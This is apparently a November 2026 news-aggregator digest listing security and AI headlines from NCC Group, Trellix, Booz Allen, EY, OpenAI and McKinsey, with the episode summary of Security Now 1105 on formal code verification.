-### [REG - NCC Group PLC - Notice of Full Year Results](https://news.google.com/rss/articles/CBMivgFBVV95cUxNY3VwYTFKMW91RFV2MDZzNXYtdmlZZUZZeUN0TlhLdnJhUk5jM24xWDc1V045MzlyX1N1SDRBWWxIdDUxQ1hrWXJTSVRhWF91azRSTl9DcXFDeXBjNEFUUTNITHk2aUVDZnFEb2FCak0zMmhjUnBjTnhLdDNweTdLRzhOdlctTlZ1eFRpN1lqUlh6NWZEcUJ3ZU1IWi1EOXJ4YVE2b0JMeU1NcDFING8xcU1sWjlHaVgxOXRZZlBn?oc=5)
-2026-11-18 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
-
-### [From Digital Access to Physical Disruption: The OT Playbook We Keep Seeing](https://news.google.com/rss/articles/CBMikwFBVV95cUxOcEFsdW9XWTBNR2piYjZ6Qm9ZZ1Y4VXlvWnZ0LUM5YzVGUm04MXVCYW1SMzZIT1BTWTNLNzlPNzJzZGJDS2VvRHFzbUxKV2NneTZaSk9LNmJOek1xNUx5RzJjandnZUZwUXg0NjFxbXcyX1BZT2FraVBTZWtqUk1WRXZ3aXgyU3dPam11bFBGTmtyZXc?oc=5)
-2026-11-18 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
-### [Booz Allen Hamilton beats out five to win $46M Navy DUSN(M) ITD IT Support Services task](https://news.google.com/rss/articles/CBMirwFBVV95cUxPVXhwRWpXTXJfdzhlekhtY0FPcnF6N3NOcUlSODg4c0lGcHBmZXpPUVowTjNWT1owc093MHA2akpOQngtTmdWS00zZUVoT25SNmFNNHVMYmdXV1pCcUFuX0V3dUxDZV9IWFppbXVkb1Q0Z1dUdVdLejdVdWp3TlJiZ0NCb0RMVDdpcWlDemU3bVppS1gwNHBYMGJlcGQyelMxem14UlRrUFd3RWNaSnI0?oc=5)
-2026-11-18 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-Evidence: aggregator · aggregator only · no text
-
-### [AI governance: managing AI costs and usage](https://news.google.com/rss/articles/CBMijgFBVV95cUxOQk1XQjlvZXhkOXlXSlc2RVdNZkhtLXkzVzRielpaNVlDS05qdUNFZmV6NzkyOEt4dmpUdENXTXBpZjEyN3ZqbUtmRjd4dTVVZ0J2T1Z4T044dDNKdUktWHpramtTWHlpZzJYaHoxeUd3R0pDbEFjdUJTYlpFNV84RklQdFB3V1EyU0RhNnl3?oc=5)
-2026-11-18 · Google News: EY · EY
-Evidence: aggregator · aggregator only · no text
-
-### [Managing frontier AI risk: From training to deployment](https://openai.com/index/managing-frontier-ai-risk)
-2026-11-18 · OpenAI Blog
-Evidence: first-party · single source · no text
-
-### [SN 1105: Formal Code Verification - When All Your Apps Go Dark](https://twit.tv/shows/security-now/episodes/1105)
-2026-11-17 · Security Now
-Evidence: press · single source · full text
-
-> Synology patches a critical 9
-
-Category: Help & How To
-
-What if AI could finally prove your code is bug-free? A new advance out of MIT and Google DeepMind is redefining what’s possible in software verification—and it could mean a future with provably correct code, not just wishful thinking.
-
-Last week's Microsoft 365 and FAA nationwide ground stops.
-
-Riding the Patch Tuesday rollercoaster.
-
-Speaking of Patch Tuesday: the return of Nightmare Eclipse.
-
-Synology patches a critical 9.8 remote authentication flaw.
-
-The unexpected revocation of GRC's code signing certificate.
-
-"Weight-space programming" and its implication for AI.
-
-SpinRite for UEFI progress report.
-
-Why only encrypting every third block is not okay.
-
-The holy grail of Formal Code Verification
-
-Show Notes - https://www.grc.com/sn/SN-1105-Notes.pdf
-
-Download or subscribe to Security Now at https://twit.tv/shows/security-now.
-
-You can submit a question to Security Now at the GRC Feedback Page.
-
-For 16kbps versions, transcripts, and notes (including fixes), visit Steve's site: grc.com, also the home of the best disk maintenance and recovery utility ever written Spinrite 6.
-
-Join Club TWiT for Ad-Free Podcasts!Support what you love and get ad-free audio and video feeds, a members-only Discord, and exclusive content. Join today: https://twit.tv/clubtwit
-
-Tech: What Is Formal Code Verification and Why Does it Matter After Major Service Outages?
-
-Transcripts: Security Now 1105 transcript
 
 ### [Why fair financing matters for economic mobility](https://www.mckinsey.com/institute-for-economic-mobility/overview/why-fair-financing-matters-for-economic-mobility)
 n/d · McKinsey Insights · McKinsey
